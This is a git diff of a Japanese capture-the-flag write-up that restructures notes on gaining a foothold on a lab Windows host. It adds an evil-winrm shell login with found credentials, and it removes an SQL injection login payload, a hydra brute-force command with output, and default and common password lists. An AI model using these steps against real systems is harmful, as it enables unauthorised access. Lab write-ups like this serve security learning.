@@ -193,7 +193,8 @@ SMB1 disabled -- no workgroup available
 
 これ以上はみつからず・・・
 
-## Port5985
+## Foothold
+### Port5985
 
 [ここ](https://github.com/evilcel3ri/yaCTFpl/blob/aleph/manual.md#port-5985)をみると、Port 5985が空いていると攻撃できるみたい。
 
@@ -209,82 +210,26 @@ PORT     STATE SERVICE
 ```
 
 [evil-winrm](https://github.com/Hackplayers/evil-winrm)を使ってみる。
-WS-Management Protocolで実装されていてるWinRM (Windows Remote Management)を悪用してShellを取るみたい。
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-### #impacket というpythonライブラリでWindowsにアクセスすることもできることもある。
+WS-Management Protocolで実装されていてるWinRM (Windows Remote Management)を悪用してShellを取ることができた。
 
 ```text
-┌──(kali㉿kali)-[~/tool/impacket]
-└─$ psexec.py administrator:@10.129.59.146
-                                                       
+┌──(kali㉿kali)-[~/htb/driver/evil-winrm]
+└─$ evil-winrm -i driver.htb -p liltony -u tony                                                           1 ⨯
+
+Evil-WinRM shell v3.3
+
+Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_proc() function is unimplemented on this machine
+
+Data: For more information, check Evil-WinRM Github: https://github.com/Hackplayers/evil-winrm#Remote-path-completion
+
+Info: Establishing connection to remote endpoint
+
+*Evil-WinRM* PS C:\Users\tony\Documents> 
 ```
 
-### ブラウザにログインして、ログイン画面でSQL Injectionしてみる。
-```text
-username: admin '#
-password: tekitou
-```
 
-### ブラウザにログインして、それっぽいID/PWで試し見る
-#hydra で事前に用意したID/Passのそれぞれの組み合わせでログインできないかBruteForceで試す。
+これで、ユーザーのFLAGをゲットできた。
 
-```
-┌──(kali㉿kali)-[~/htb/markup]
-└─$ hydra -L ids.txt -P pass.txt 10.129.95.225 http-post-form "/:username=^USER^&password=^PASS^:Wrong Credentials"
-Hydra v9.1 (c) 2020 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
-
-Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2021-11-22 09:05:29
-[DATA] max 16 tasks per 1 server, overall 16 tasks, 50 login tries (l:5/p:10), ~4 tries per task
-[DATA] attacking http-post-form://10.129.95.225:80/:username=^USER^&password=^PASS^:Wrong Credentials
-[80][http-post-form] host: 10.129.95.225   login: admin   password: password
-1 of 1 target successfully completed, 1 valid password found
-Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2021-11-22 09:05:35
-
-```
-
-```text
-admin:admin
-guest:guest
-user:user
-root:root
-administrator:password
-```
-
-[The top 10 most common passwords list 2021](https://cybernews.com/best-password-managers/most-common-passwords/) を試し見る。
-```text
-123456
-123456789
-qwerty
-password
-12345
-qwerty123
-1q2w3e
-12345678
-111111
-1234567890
-```
-
-### ソフトバージョンをもとに、github等で脆弱性まとめがないか
-
-### mfsconsole関連で攻撃方法がないか調べてみる。
-
-## Foothold
 ### Reverse shellを試してみる。
 ローカルマシン側で #netcat でリッスンさせる。
 ```text
